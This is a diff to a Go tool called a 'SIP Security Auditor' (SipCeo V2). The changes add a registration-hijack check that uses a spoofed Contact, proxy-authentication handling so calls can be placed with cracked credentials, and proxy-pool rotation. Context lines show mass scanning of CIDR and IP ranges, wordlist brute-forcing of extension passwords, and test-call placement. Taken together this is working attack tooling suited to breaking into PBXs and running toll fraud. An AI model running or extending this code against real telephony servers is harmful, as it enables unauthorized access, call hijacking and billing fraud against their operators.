 		From:       fmt.Sprintf(`"Anonymous" <sip:anonymous@anonymous.invalid>;tag=%s`, generateTag()),
 		To:         fmt.Sprintf("<sip:%s@%s>", ext, v.host),
-		Contact:    "<sip:anonymous@0.0.0.0:5060>",
+		Contact:    makeContact("anonymous"),
 		Headers: map[string]string{
 			"Content-Type": "application/sdp",
 		},
 		Body: buildMinimalSDP(),
-	}
-	req.Via = fmt.Sprintf("SIP/2.0/%s 0.0.0.0:5060;branch=%s;rport",
-		strings.ToUpper(transport.Protocol()), generateBranch())
-
-	if err := transport.Send(buildSIPRequest(req)); err != nil {
-		return nil
+		Via:  makeVia(transport.Protocol()),
 	}
 
-	raw, err := transport.Receive(v.timeout)
+	raw, err := sendAndReceive(transport, buildSIPRequest(req), v.timeout)
 	if err != nil {
 		return nil
 	}
@@ -1636,17 +1838,75 @@ func (v *VulnEngine) checkAnonInvite(ext string) *VulnResult {
 		CSeq:       1,
 		From:       req.From,
 		To:         req.To,
+		Via:        req.Via,
 	}
-	cancelReq.Via = req.Via
 	_ = transport.Send(buildSIPRequest(cancelReq))
 
 	if resp.StatusCode == 100 || resp.StatusCode == 180 || resp.StatusCode == 183 {
 		return &VulnResult{
 			Server:   v.host,
 			Port:     v.port,
-			VulnType: "ANON_INVITE",
+			VulnType: "V7_ANON_INVITE",
 			Severity: "HIGH",
 			Details:  fmt.Sprintf("Server allows anonymous calls to extension %s", ext),
+		}
+	}
+	return nil
+}
+
+// V8: Registration Hijack — tests if server allows re-registration over existing binding
+func (v *VulnEngine) checkRegistrationHijack(ext string, challenge *DigestChallenge) *VulnResult {
+	if challenge == nil {
+		return nil
+	}
+
+	// Try to register the same extension from a different Contact
+	transport, err := createTransport(v.host, v.port, v.protocol)
+	if err != nil {
+		return nil
+	}
+	defer transport.Close()
+
+	uri := fmt.Sprintf("sip:%s:%d", v.host, v.port)
+	// Use a spoofed Contact address (different from current binding)
+	spoofedContact := fmt.Sprintf("<sip:%s@%s:9999>", ext, localIP)
+
+	authHeader := buildAuthHeader(challenge, ext, ext, "REGISTER", uri)
+
+	req := &SIPRequest{
+		Method:     "REGISTER",
+		RequestURI: uri,
+		From:       fmt.Sprintf("<sip:%s@%s>;tag=%s", ext, v.host, generateTag()),
+		To:         fmt.Sprintf("<sip:%s@%s>", ext, v.host),
+		Contact:    spoofedContact,
+		Headers: map[string]string{
+			"Authorization": authHeader,
+			"Expires":       "3600",
+		},
+		Via: makeVia(transport.Protocol()),
+	}
+
+	raw, err := sendAndReceive(transport, buildSIPRequest(req), v.timeout)
+	if err != nil {
+		return nil
+	}
+
+	resp := parseSIPResponse(raw)
+	// If 200 OK with the same simple creds, the server allows easy rebinding
+	if resp.StatusCode == 200 {
+		// Check if Contact header in response contains our spoofed address
+		contactResp := resp.Headers["Contact"]
+		if contactResp == "" {
+			contactResp = resp.Headers["contact"]
+		}
+		if strings.Contains(contactResp, ":9999") {
+			return &VulnResult{
+				Server:   v.host,
+				Port:     v.port,
+				VulnType: "V8_REG_HIJACK",
+				Severity: "CRITICAL",
+				Details:  fmt.Sprintf("Extension %s can be re-registered from different contact — registration hijack possible", ext),
+			}
 		}
 	}
 	return nil
@@ -1665,12 +1925,25 @@ func (v *VulnEngine) checkTLSSupport() *VulnResult {
 		return &VulnResult{
 			Server:   v.host,
 			Port:     v.port,
-			VulnType: "NO_TLS",
+			VulnType: "V9_NO_TLS",
 			Severity: "MEDIUM",
 			Details:  "Server does not support TLS on port 5061",
 		}
 	}
-	conn.Close()
+	defer conn.Close()
+
+	// Check TLS version
+	state := conn.ConnectionState()
+	if state.Version < tls.VersionTLS12 {
+		return &VulnResult{
+			Server:   v.host,
+			Port:     v.port,
+			VulnType: "V9_WEAK_TLS",
+			Severity: "MEDIUM",
+			Details:  fmt.Sprintf("Server supports weak TLS version: %#04x", state.Version),
+		}
+	}
+
 	return nil
 }
 
@@ -1686,9 +1959,14 @@ var cveDatabase = []CVECheck{
 	{"Asterisk", "18.10.0", "CVE-2022-26498", "CRITICAL"},
 	{"Asterisk", "16.8.0", "CVE-2019-18610", "CRITICAL"},
 	{"Asterisk", "18.15.0", "CVE-2022-42889", "HIGH"},
+	{"Asterisk", "21.0.0", "CVE-2023-49294", "HIGH"},
+	{"Asterisk", "20.5.1", "CVE-2023-49786", "HIGH"},
 	{"FreeSWITCH", "1.10.7", "CVE-2021-37624", "HIGH"},
+	{"FreeSWITCH", "1.10.9", "CVE-2023-40018", "HIGH"},
 	{"Kamailio", "5.5.0", "CVE-2021-33554", "HIGH"},
+	{"Kamailio", "5.7.0", "CVE-2023-33965", "HIGH"},
 	{"OpenSIPS", "3.1.7", "CVE-2021-37857", "MEDIUM"},
+	{"OpenSIPS", "3.3.0", "CVE-2023-27596", "HIGH"},
 }
 
 func (v *VulnEngine) checkCVE(banner string) []VulnResult {
@@ -1743,7 +2021,7 @@ func compareVersions(a, b string) int {
 	return 0
 }
 
-// runVulnScan runs all vulnerability checks
+// runVulnScan runs all 10 vulnerability checks
 func (v *VulnEngine) runVulnScan(ext string, challenge *DigestChallenge, banner string) []VulnResult {
 	var results []VulnResult
 
@@ -1751,37 +2029,38 @@ func (v *VulnEngine) runVulnScan(ext string, challenge *DigestChallenge, banner 
 	if r := v.checkNoAuth(ext); r != nil {
 		results = append(results, *r)
 	}
-
 	// V2: Empty Password
 	if r := v.checkEmptyPassword(ext, challenge); r != nil {
 		results = append(results, *r)
 	}
-
+	// V3: IP-Based Trust
+	if r := v.checkIPTrust(ext); r != nil {
+		results = append(results, *r)
+	}
 	// V4: Static Nonce
 	if r := v.checkStaticNonce(); r != nil {
 		results = append(results, *r)
 	}
-
 	// V5: Algorithm Downgrade
 	if r := v.checkAlgoDowngrade(ext, challenge); r != nil {
 		results = append(results, *r)
 	}
-
 	// V6: QOP Bypass
 	if r := v.checkQOPBypass(ext, challenge); r != nil {
 		results = append(results, *r)
 	}
-
 	// V7: Anonymous INVITE
 	if r := v.checkAnonInvite(ext); r != nil {
 		results = append(results, *r)
 	}
-
+	// V8: Registration Hijack
+	if r := v.checkRegistrationHijack(ext, challenge); r != nil {
+		results = append(results, *r)
+	}
 	// V9: TLS Support
 	if r := v.checkTLSSupport(); r != nil {
 		results = append(results, *r)
 	}
-
 	// V10: CVE Match
 	cveResults := v.checkCVE(banner)
 	results = append(results, cveResults...)
@@ -1812,7 +2091,8 @@ func tryRegister(host string, port int, protocol, ext, username, password string
 	}
 	defer transport.Close()
 
-	timeout := time.Duration(globalConfig.Timeout) * time.Second
+	cfg := getConfig()
+	timeout := time.Duration(cfg.Timeout) * time.Second
 	uri := fmt.Sprintf("sip:%s:%d", host, port)
 
 	// Step 1: Initial REGISTER (expect 401)
@@ -1821,17 +2101,12 @@ func tryRegister(host string, port int, protocol, ext, username, password string
 		RequestURI: uri,
 		From:       fmt.Sprintf("<sip:%s@%s>;tag=%s", ext, host, generateTag()),
 		To:         fmt.Sprintf("<sip:%s@%s>", ext, host),
-		Contact:    fmt.Sprintf("<sip:%s@0.0.0.0:5060>", ext),
+		Contact:    makeContact(ext),
 		Headers:    map[string]string{"Expires": "3600"},
-	}
-	req.Via = fmt.Sprintf("SIP/2.0/%s 0.0.0.0:5060;branch=%s;rport",
-		strings.ToUpper(transport.Protocol()), generateBranch())
-
-	if err := transport.Send(buildSIPRequest(req)); err != nil {
-		return nil, nil
+		Via:        makeVia(transport.Protocol()),
 	}
 
-	raw, err := transport.Receive(timeout)
+	raw, err := sendAndReceive(transport, buildSIPRequest(req), timeout)
 	if err != nil {
 		return nil, nil
 	}
@@ -1880,21 +2155,16 @@ func tryRegister(host string, port int, protocol, ext, username, password string
 		RequestURI: uri,
 		From:       fmt.Sprintf("<sip:%s@%s>;tag=%s", ext, host, generateTag()),
 		To:         fmt.Sprintf("<sip:%s@%s>", ext, host),
-		Contact:    fmt.Sprintf("<sip:%s@0.0.0.0:5060>", ext),
+		Contact:    makeContact(ext),
 		CSeq:       2,
 		Headers: map[string]string{
 			authKey:   authHeader,
 			"Expires": "3600",
 		},
-	}
-	req2.Via = fmt.Sprintf("SIP/2.0/%s 0.0.0.0:5060;branch=%s;rport",
-		strings.ToUpper(transport2.Protocol()), generateBranch())
-
-	if err := transport2.Send(buildSIPRequest(req2)); err != nil {
-		return nil, challenge
+		Via: makeVia(transport2.Protocol()),
 	}
 
-	raw2, err := transport2.Receive(timeout)
+	raw2, err := sendAndReceive(transport2, buildSIPRequest(req2), timeout)
 	if err != nil {
 		return nil, challenge
 	}
@@ -1922,7 +2192,7 @@ func tryRegister(host string, port int, protocol, ext, username, password string
 }
 
 // ============================================================================
-// 9. CALL TEST ENGINE
+// 9. CALL TEST ENGINE — with 407 Proxy-Authenticate handling
 // ============================================================================
 
 type CallTestResult struct {
@@ -1940,7 +2210,8 @@ func placeTestCall(session *RegisteredSession, destination string) *CallTestResu
 	}
 	defer transport.Close()
 
-	timeout := time.Duration(globalConfig.Timeout) * time.Second
+	cfg := getConfig()
+	timeout := time.Duration(cfg.Timeout) * time.Second
 	uri := fmt.Sprintf("sip:%s@%s:%d", destination, session.Server, session.Port)
 	callID := generateCallID()
 	fromTag := generateTag()
@@ -1951,16 +2222,15 @@ func placeTestCall(session *RegisteredSession, destination string) *CallTestResu
 		CallID:     callID,
 		From:       fmt.Sprintf("<sip:%s@%s>;tag=%s", session.Extension, session.Server, fromTag),
 		To:         fmt.Sprintf("<sip:%s@%s>", destination, session.Server),
-		Contact:    fmt.Sprintf("<sip:%s@0.0.0.0:5060>", session.Extension),
+		Contact:    makeContact(session.Extension),
 		Headers: map[string]string{
 			"Content-Type": "application/sdp",
 		},
 		Body: buildMinimalSDP(),
+		Via:  makeVia(transport.Protocol()),
 	}
-	req.Via = fmt.Sprintf("SIP/2.0/%s 0.0.0.0:5060;branch=%s;rport",
-		strings.ToUpper(transport.Protocol()), generateBranch())
 
-	// If we have credentials, add auth
+	// Pre-emptive auth if we have credentials
 	if session.Password != "" && session.Realm != "" {
 		challenge := &DigestChallenge{
 			Realm:     session.Realm,
@@ -1972,18 +2242,32 @@ func placeTestCall(session *RegisteredSession, destination string) *CallTestResu
 		req.Headers["Authorization"] = authHeader
 	}
 
-	if err := transport.Send(buildSIPRequest(req)); err != nil {
-		return nil
-	}
-
-	raw, err := transport.Receive(timeout)
+	raw, err := sendAndReceive(transport, buildSIPRequest(req), timeout)
 	if err != nil {
 		return nil
 	}
 
 	resp := parseSIPResponse(raw)
 
-	// Always CANCEL
+	// Handle 407 Proxy-Authenticate by re-sending with Proxy-Authorization
+	if resp.StatusCode == 407 && resp.WWWAuth != nil && session.Password != "" {
+		transport2, err2 := createTransport(session.Server, session.Port, session.Transport)
+		if err2 == nil {
+			defer transport2.Close()
+
+			proxyAuth := buildAuthHeader(resp.WWWAuth, session.Username, session.Password, "INVITE", uri)
+			req.CSeq = 2
+			req.Headers["Proxy-Authorization"] = proxyAuth
+			req.Via = makeVia(transport2.Protocol())
+
+			raw2, err2 := sendAndReceive(transport2, buildSIPRequest(req), timeout)
+			if err2 == nil {
+				resp = parseSIPResponse(raw2)
+			}
+		}
+	}
+
+	// Always CANCEL to clean up
 	cancelReq := &SIPRequest{
 		Method:     "CANCEL",
 		RequestURI: uri,
@@ -1991,8 +2275,8 @@ func placeTestCall(session *RegisteredSession, destination string) *CallTestResu
 		CSeq:       1,
 		From:       req.From,
 		To:         req.To,
+		Via:        req.Via,
 	}
-	cancelReq.Via = req.Via
 	_ = transport.Send(buildSIPRequest(cancelReq))
 
 	result := &CallTestResult{
@@ -2014,9 +2298,9 @@ func placeTestCall(session *RegisteredSession, destination string) *CallTestResu
 
 func buildMinimalSDP() string {
 	return "v=0\r\n" +
-		"o=sipcheck 0 0 IN IP4 0.0.0.0\r\n" +
+		"o=sipcheck 0 0 IN IP4 " + localIP + "\r\n" +
 		"s=SipCeo\r\n" +
-		"c=IN IP4 0.0.0.0\r\n" +
+		"c=IN IP4 " + localIP + "\r\n" +
 		"t=0 0\r\n" +
 		"m=audio 8000 RTP/AVP 0 8 101\r\n" +
 		"a=rtpmap:0 PCMU/8000\r\n" +
@@ -2060,7 +2344,55 @@ func (r *RateController) adjust(statusCode int) {
 }
 
 // ============================================================================
-// 11. TARGET PARSING (IP, CIDR, Range, Domain)
+// 11. PROXY POOL — optional SOCKS/HTTP proxy rotation
+// ============================================================================
+
+type ProxyPool struct {
+	proxies []string
+	index   int
+	mu      sync.Mutex
+}
+
+func NewProxyPool(filename string) *ProxyPool {
+	pool := &ProxyPool{}
+	if filename == "" {
+		return pool
+	}
+
+	f, err := os.Open(filename)
+	if err != nil {
+		return pool
+	}
+	defer f.Close()
+
+	scanner := bufio.NewScanner(f)
+	for scanner.Scan() {
+		line := strings.TrimSpace(scanner.Text())
+		if line != "" && !strings.HasPrefix(line, "#") {
+			pool.proxies = append(pool.proxies, line)
+		}
+	}
+	return pool
+}
+
+func (p *ProxyPool) Next() string {
+	p.mu.Lock()
+	defer p.mu.Unlock()
+
+	if len(p.proxies) == 0 {
+		return ""
+	}
+	proxy := p.proxies[p.index%len(p.proxies)]
+	p.index++
+	return proxy
+}
+
+func (p *ProxyPool) Size() int {
+	return len(p.proxies)
+}
+
+// ============================================================================
+// 12. TARGET PARSING (IP, CIDR, Range, Domain)
 // ============================================================================
 
 type Target struct {
@@ -2093,10 +2425,11 @@ func parseTargets(filename string) ([]Target, error) {
 }
 
 func parseSingleTarget(line string) []Target {
-	// Remove comments
 	if idx := strings.Index(line, "#"); idx >= 0 {
 		line = strings.TrimSpace(line[:idx])
 	}
+
+	cfg := getConfig()
 
 	// Check for CIDR: 192.168.1.0/24:5060
 	if strings.Contains(line, "/") {
@@ -2112,7 +2445,7 @@ func parseSingleTarget(line string) []Target {
 	parts := strings.Split(line, ":")
 	host := parts[0]
 	port := 5060
-	protocol := globalConfig.Transport
+	protocol := cfg.Transport
 
 	if len(parts) >= 2 {
 		if p, err := strconv.Atoi(parts[1]); err == nil {
@@ -2135,6 +2468,7 @@ func parseSingleTarget(line string) []Target {
 }
 
 func parseCIDR(line string) []Target {
+	cfg := getConfig()
 	parts := strings.Split(line, ":")
 	cidr := parts[0]
 	port := 5060
@@ -2152,7 +2486,7 @@ func parseCIDR(line string) []Target {
 		targets = append(targets, Target{
 			Host:     ip.String(),
 			Port:     port,
-			Protocol: globalConfig.Transport,
+			Protocol: cfg.Transport,
 		})
 	}
 
@@ -2165,7 +2499,7 @@ func parseCIDR(line string) []Target {
 }
 
 func parseRange(line string) []Target {
-	// 192.168.1.1-50:5060
+	cfg := getConfig()
 	re := regexp.MustCompile(`(\d+\.\d+\.\d+\.)(\d+)-(\d+):?(\d*)`)
 	m := re.FindStringSubmatch(line)
 	if len(m) < 4 {
@@ -2185,7 +2519,7 @@ func parseRange(line string) []Target {
 		targets = append(targets, Target{
 			Host:     fmt.Sprintf("%s%d", prefix, i),
 			Port:     port,
-			Protocol: globalConfig.Transport,
+			Protocol: cfg.Transport,
 		})
 	}
 	return targets
@@ -2201,7 +2535,7 @@ func incrementIP(ip net.IP) {
 }
 
 // ============================================================================
-// 12. RESULT CLASSIFIER + OUTPUT FILES
+// 13. RESULT CLASSIFIER + OUTPUT FILES
 // ============================================================================
 
 type AuditResult struct {
@@ -2268,10 +2602,10 @@ func saveEnumeratedExtensions(host string, port int, results []EnumResult) {
 }
 
 // ============================================================================
-// 13. WORKER POOL + MAIN AUDIT LOGIC
+// 14. WORKER POOL + MAIN AUDIT LOGIC
 // ============================================================================
 
-// Global stats
+// Global stats (atomic for thread safety)
 var stats struct {
 	extensionsFound  int64
 	registered       int64
@@ -2281,8 +2615,8 @@ var stats struct {
 	processedTargets int64
 }
 
-// SSE event channel for WebUI
-var sseChannel = make(chan SSEEvent, 1000)
+// SSE event broadcasting — supports multiple clients
+var sseBroadcaster = NewSSEBroadcaster()
 
 type SSEEvent struct {
 	Type    string `json:"type"`
@@ -2290,16 +2624,52 @@ type SSEEvent struct {
 	Data    string `json:"data,omitempty"`
 }
 
-func emitSSE(eventType, message string) {
-	select {
-	case sseChannel <- SSEEvent{Type: eventType, Message: message}:
-	default:
-		// Channel full, skip
+type SSEBroadcaster struct {
+	clients map[chan SSEEvent]bool
+	mu      sync.RWMutex
+}
+
+func NewSSEBroadcaster() *SSEBroadcaster {
+	return &SSEBroadcaster{
+		clients: make(map[chan SSEEvent]bool),
 	}
+}
+
+func (b *SSEBroadcaster) Subscribe() chan SSEEvent {
+	ch := make(chan SSEEvent, 100)
+	b.mu.Lock()
+	b.clients[ch] = true
+	b.mu.Unlock()
+	return ch
+}
+
+func (b *SSEBroadcaster) Unsubscribe(ch chan SSEEvent) {
+	b.mu.Lock()
+	delete(b.clients, ch)
+	close(ch)
+	b.mu.Unlock()
+}
+
+func (b *SSEBroadcaster) Broadcast(event SSEEvent) {
+	b.mu.RLock()
+	defer b.mu.RUnlock()
+
+	for ch := range b.clients {
+		select {
+		case ch <- event:
+		default:
+			// Client too slow, skip
+		}
+	}
+}
+
+func emitSSE(eventType, message string) {
+	sseBroadcaster.Broadcast(SSEEvent{Type: eventType, Message: message})
 }
 
 func auditTarget(target Target) *AuditResult {
 	result := &AuditResult{Target: target}
+	cfg := getConfig()
 
 	emitSSE("info", fmt.Sprintf("[*] Scanning %s:%d (%s)", target.Host, target.Port, target.Protocol))
 
@@ -2313,8 +2683,8 @@ func auditTarget(target Target) *AuditResult {
 	emitSSE("info", fmt.Sprintf("[+] Server: %s (%s)", discovery.ServerBanner, discovery.ServerType))
 
 	// Determine extension range
-	extFrom := globalConfig.ExtRangeFrom
-	extTo := globalConfig.ExtRangeTo
+	extFrom := cfg.ExtRangeFrom
+	extTo := cfg.ExtRangeTo
 	if extFrom == 0 {
 		extFrom = discovery.Profile.Range[0]
 	}
@@ -2322,7 +2692,7 @@ func auditTarget(target Target) *AuditResult {
 		extTo = discovery.Profile.Range[1]
 	}
 
-	mode := globalConfig.Mode
+	mode := cfg.Mode
 
 	// Phase 2: Enumeration
 	if mode == "full" || mode == "enumerate" {
@@ -2357,7 +2727,6 @@ func auditTarget(target Target) *AuditResult {
 	if mode == "full" || mode == "crack" {
 		var extensionsToTest []string
 		if mode == "crack" {
-			// In crack-only mode, test the full range
 			for ext := extFrom; ext <= extTo; ext++ {
 				extensionsToTest = append(extensionsToTest, strconv.Itoa(ext))
 			}
@@ -2368,7 +2737,7 @@ func auditTarget(target Target) *AuditResult {
 		}
 
 		// Load user wordlist
-		userWordlist := loadWordlist(globalConfig.WordlistFile)
+		userWordlist := loadWordlist(cfg.WordlistFile)
 
 		for _, ext := range extensionsToTest {
 			usernames := generateUsernames(ext)
@@ -2392,14 +2761,14 @@ func auditTarget(target Target) *AuditResult {
 							target.Host, target.Port, ext, user, pass, session.ExploitType))
 
 						// Test call if configured
-						if globalConfig.TestCallNumber != "" {
-							callResult := placeTestCall(session, globalConfig.TestCallNumber)
+						if cfg.TestCallNumber != "" {
+							callResult := placeTestCall(session, cfg.TestCallNumber)
 							if callResult != nil {
 								result.CallResults = append(result.CallResults, *callResult)
 								if callResult.Success {
 									atomic.AddInt64(&stats.callsSuccessful, 1)
-									emitSSE("call", fmt.Sprintf("[CALL_OK] %s→%s status=%d %s",
-										ext, globalConfig.TestCallNumber, callResult.StatusCode, callResult.Reason))
+									emitSSE("call", fmt.Sprintf("[CALL_OK] %s->%s status=%d %s",
+										ext, cfg.TestCallNumber, callResult.StatusCode, callResult.Reason))
 								}
 							}
 						}
@@ -2450,11 +2819,14 @@ func loadConfig() Config {
 	if cfg.Transport == "" {
 		cfg.Transport = "udp"
 	}
+	if cfg.MaxRetries == 0 {
+		cfg.MaxRetries = 3
+	}
 	return cfg
 }
 
 func main() {
-	globalConfig = loadConfig()
+	setConfig(loadConfig())
 
 	// Check for CLI mode
 	if len(os.Args) > 1 {
@@ -2472,6 +2844,7 @@ func main() {
 		case "version":
 			fmt.Println("SipCeo V2 — SIP Security Auditor")
 			fmt.Println("Version: 2.0.0")
+			fmt.Println("Local IP:", localIP)
 			return
 		default:
 			fmt.Println("Usage: sipceo [scan|web|version]")
@@ -2491,19 +2864,20 @@ func main() {
 }
 
 func runCLIScan() {
-	targets, err := parseTargets(globalConfig.TargetsFile)
+	cfg := getConfig()
+	targets, err := parseTargets(cfg.TargetsFile)
 	if err != nil {
 		log.Fatalf("Error loading targets: %v", err)
 	}
 
 	stats.totalTargets = int64(len(targets))
-	fmt.Printf("[*] Loaded %d targets, mode=%s, threads=%d\n", len(targets), globalConfig.Mode, globalConfig.Threads)
+	fmt.Printf("[*] Loaded %d targets, mode=%s, threads=%d\n", len(targets), cfg.Mode, cfg.Threads)
 
 	// Worker pool
 	targetCh := make(chan Target, len(targets))
 	var wg sync.WaitGroup
 
-	for i := 0; i < globalConfig.Threads; i++ {
+	for i := 0; i < cfg.Threads; i++ {
 		wg.Add(1)
 		go func() {
 			defer wg.Done()
@@ -2526,17 +2900,3 @@ func runCLIScan() {
 	fmt.Printf("    Calls OK:         %d\n", atomic.LoadInt64(&stats.callsSuccessful))
 	fmt.Printf("    Vulnerabilities:  %d\n", atomic.LoadInt64(&stats.vulnsFound))
 }
-
-// ============================================================================
-// UTILITY: used by other files
-// ============================================================================
-
-// Unused import guards
-var (
-	_ = filepath.Base
-	_ = io.EOF
-	_ = big.NewInt
-	_ = bufio.NewReader
-	_ = sort.Strings
-	_ = math.Min
-)
